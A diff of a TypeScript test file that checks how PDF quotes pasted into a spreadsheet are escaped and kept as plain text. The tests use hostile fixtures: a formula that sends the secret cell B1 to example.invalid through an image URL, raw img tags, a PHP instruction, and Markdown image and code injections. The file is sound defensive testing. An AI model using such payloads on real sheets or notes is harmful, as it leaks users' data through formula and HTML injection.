@@ -3,8 +3,13 @@ import { parseCell, parseRange } from './address'
 import { pasteData } from './commands'
 import { cellAt, clearRanges, pasteBlock, setInput, setStyle } from './edit'
 import { spreadsheetWith } from './engine/workbook-fixture'
+import { escapeQuoted } from '../pdf/core/markdown-escape'
+import { drawnAsMarkdown, shownText } from './display'
+import { Workbook } from './engine/workbook'
 import { parseSheet, serializeSheet, valuesSection } from './format'
 import { mergeSheets } from './merge'
+import { sheetValuesSection } from './note-values'
+import { sheetReading, spreadsheetToMarkdown } from './table-convert'
 import { chartDefinitionOf, isSheetPdfPart, type Spreadsheet } from './model'
 import { quoteSourceOf, sheetPdfPaste, withPdfPart, withQuoteCell } from './pdf-parts'
 import { withRewrittenRanges } from './relocate'
@@ -18,18 +23,15 @@ const at = (cell: string) => parseCell(cell)!
 describe('what pasting PDF things into a sheet makes', () => {
 	test('a region or page embed floats as a PDF part; a quote callout becomes a quote cell', () => {
 		expect(sheetPdfPaste(region)).toEqual({ kind: 'part', link: '[[Paper.pdf#page=3&rect=72,300,410,460]]', width: 451, height: 213 })
-		expect(sheetPdfPaste(quote)).toEqual({ kind: 'quote', text: 'Energy is conserved in every closed system.', source: '[[Physics.pdf#page=3&id=q7|Halliday, p. 3]]' })
+		expect(sheetPdfPaste(quote)).toEqual({ kind: 'quote', text: "'Energy is conserved in every closed system.", source: '[[Physics.pdf#page=3&id=q7|Halliday, p. 3]]' })
 		expect(sheetPdfPaste('a\tb\nc\td')).toBeNull()
 		expect(sheetPdfPaste('![[Budget#Spending]]')).toBeNull()
 	})
 
-	test("a quote's escaped words go in as the PDF has them where the cell shows them as written, else stay escaped", () => {
+	test("a quote's escaped words go in as the PDF has them, kept as text by the sheet's '", () => {
 		const copied = (words: string) => `> [!quote]\n> ${words}\n> — [[Physics.pdf#page=3&id=q7|Halliday, p. 3]]`
-		// Plain words: no backslashes in the cell.
-		expect(sheetPdfPaste(copied('costs \\$5 \\[sic\\] as in [12]'))).toMatchObject({ text: 'costs $5 [sic] as in [12]' })
-		// Words the cell would draw as Markdown stay escaped, so the image in them can't load.
-		expect(sheetPdfPaste(copied('see \\!\\[\\](https://t.example/x)'))).toMatchObject({ text: 'see \\!\\[\\](https://t.example/x)' })
-		expect(sheetPdfPaste(copied('area \\$x^2\\$'))).toMatchObject({ text: 'area \\$x^2\\$' })
+		expect(sheetPdfPaste(copied('costs \\$5 \\[sic\\] as in [12]'))).toMatchObject({ text: "'costs $5 [sic] as in [12]" })
+		expect(sheetPdfPaste(copied('see \\!\\[\\](https://t.example/x)'))).toMatchObject({ text: "'see ![](https://t.example/x)" })
 	})
 })
 
@@ -39,34 +41,67 @@ describe('what pasting PDF things into a sheet makes', () => {
  */
 const liveTags = (markdown: string) => [...markdown.matchAll(/(?<!\\)((?:\\\\)*)<([A-Za-z/!?][^\s>]*)/g)].map((m) => m[2])
 
-/** A table cell's Markdown as the text a reader sees: escapes read away, `&lt;` shown as `<`. */
-const shownText = (markdown: string) => markdown.replace(/\\(.)/g, '$1').replace(/&lt;/g, '<')
+/** A table cell's Markdown as the text a reader sees: its backslash escapes read away, nothing else decoded. */
+const readAway = (markdown: string) => markdown.replace(/\\(.)/g, '$1')
 
-describe('a quote with HTML in its words, pasted into a sheet', () => {
-	const copied = '> [!quote]\n> Results \\<img src="https://example.invalid/s.png"> shown \\</b> \\<?x\n> — [[Physics.pdf#page=3&id=q7|Halliday, p. 3]]'
+/** Words as *Copy quote* puts them in a callout: escaped (`escapeQuoted`), with the source line after them. */
+const copiedQuote = (words: string) => `> [!quote]\n> ${escapeQuoted(words)}\n> — [[Physics.pdf#page=3&id=q7|Halliday, p. 3]]`
 
-	test('reads as text, not HTML, in the sheet note’s values section (escaped exactly once)', () => {
-		const pasted = sheetPdfPaste(copied)
-		if (pasted?.kind !== 'quote') throw new Error('a quote cell')
-		const sheet = withQuoteCell(spreadsheetWith({}), 's1', at('A1'), pasted)
-		const input = cellAt(sheet, 's1', at('A1'))?.input ?? ''
-		const section = valuesSection(sheet, (_sheet, row, col) => (row === 0 && col === 0 ? input : ''), () => ({ start: { row: 0, col: 0 }, end: { row: 0, col: 0 } }))
-		const row = section.split('\n').find((line) => line.startsWith('| 1 |'))!
-		expect(liveTags(row)).toEqual([])
-		expect(shownText(row)).toContain('Results <img src="https://example.invalid/s.png"> shown </b> <?x')
-		// The cell itself draws its words as Markdown: no tag there either, and the same words shown.
-		expect(liveTags(input)).toEqual([])
-		expect(shownText(input)).toBe('Results <img src="https://example.invalid/s.png"> shown </b> <?x')
+/**
+ * A quote pasted into A1 of a sheet whose B1 holds a secret, calculated: what the cell's value is, whether the
+ * grid would draw it as Markdown (`drawnAsMarkdown`, read, not rendered), and the values section's row 1.
+ */
+function pastedQuote(words: string) {
+	const pasted = sheetPdfPaste(copiedQuote(words))
+	if (pasted?.kind !== 'quote') throw new Error('a quote cell')
+	const sheet = withQuoteCell(spreadsheetWith({ B1: 'secret' }), 's1', at('A1'), pasted)
+	const workbook = new Workbook(sheet)
+	const input = cellAt(sheet, 's1', at('A1'))?.input
+	const value = workbook.value('s1', 0, 0)
+	const row = sheetValuesSection(sheet, workbook).split('\n').find((line) => line.startsWith('| 1 |'))!
+	// (Row 1 is `| 1 | A1 | B1 |`; a `|` in the words is escaped, so the last ` | ` is B1's.)
+	const valuesCell = row.slice('| 1 | '.length, row.lastIndexOf(' | secret |'))
+	return { input, value, drawn: drawnAsMarkdown(input, value, shownText(input, value, undefined)), valuesCell }
+}
+
+describe('a quote pasted into a sheet is text: never calculated, never HTML', () => {
+	const hostile = {
+		formula: '=CHAR(60)&"img src=https://example.invalid/q.png?d="&B1&">"',
+		'named cell': '$x =CHAR(60)&"img src=https://example.invalid/n.png>"',
+		template: 'As shown {{=CHAR(60)&"img src=https://example.invalid/r.png>"}} in Fig. 2',
+		tag: 'Results <img src="https://example.invalid/s.png"> shown',
+		'closing tag and instruction': 'ends </div> then <?php x',
+		'image and code': 'see ![](https://example.invalid/t.png) and `$= dv.x` | piped'
+	}
+
+	for (const [kind, words] of Object.entries(hostile)) {
+		test(`${kind}: its value is the words, the grid draws them as written, the values section as text`, () => {
+			const quote = pastedQuote(words)
+			expect(quote.value).toBe(words)
+			expect(quote.drawn).toBe(false)
+			expect(liveTags(quote.valuesCell)).toEqual([])
+			// Read as Markdown, the values section shows the words as the PDF has them (no `&lt;` or `\` left over).
+			expect(readAway(quote.valuesCell)).toBe(words)
+			// No unescaped `![`, backtick or `|` (which would end the table cell early).
+			expect(quote.valuesCell).not.toMatch(/(^|[^\\])(\\\\)*(!\[|`|\|)/)
+		})
+	}
+
+	test('turned into a Markdown table, the quote is written as text too', () => {
+		for (const words of Object.values(hostile)) {
+			const pasted = sheetPdfPaste(copiedQuote(words))
+			if (pasted?.kind !== 'quote') throw new Error('a quote cell')
+			const sheet = withQuoteCell(spreadsheetWith({}), 's1', at('A1'), pasted)
+			const table = spreadsheetToMarkdown(sheet, sheetReading(sheet, new Workbook(sheet)))
+			// (A one-cell table: its header row is the quote.)
+			const header = table.split('\n')[0]
+			const cell = header.slice(2, header.lastIndexOf(' |'))
+			expect({ words, live: liveTags(cell), read: readAway(cell) }).toEqual({ words, live: [], read: words })
+		}
 	})
 
-	test('a closing tag or an instruction alone (nothing else Markdown) is kept escaped too', () => {
-		const pasted = sheetPdfPaste('> [!quote]\n> ends \\</div> then \\<?php x\n> — [[Physics.pdf#page=3&id=q7|Halliday, p. 3]]')
-		if (pasted?.kind !== 'quote') throw new Error('a quote cell')
-		const sheet = withQuoteCell(spreadsheetWith({}), 's1', at('A1'), pasted)
-		const input = cellAt(sheet, 's1', at('A1'))?.input ?? ''
-		const section = valuesSection(sheet, (_sheet, row, col) => (row === 0 && col === 0 ? input : ''), () => ({ start: { row: 0, col: 0 }, end: { row: 0, col: 0 } }))
-		expect(liveTags(section.split('\n').find((line) => line.startsWith('| 1 |'))!)).toEqual([])
-		expect(shownText(input)).toBe('ends </div> then <?php x')
+	test('plain words go in without escapes, so the cell and a search show them as written', () => {
+		expect(pastedQuote('costs $5 [sic] as in [12]')).toMatchObject({ value: 'costs $5 [sic] as in [12]', drawn: false })
 	})
 
 	test('the reader in this test sees a tag when one is there', () => {
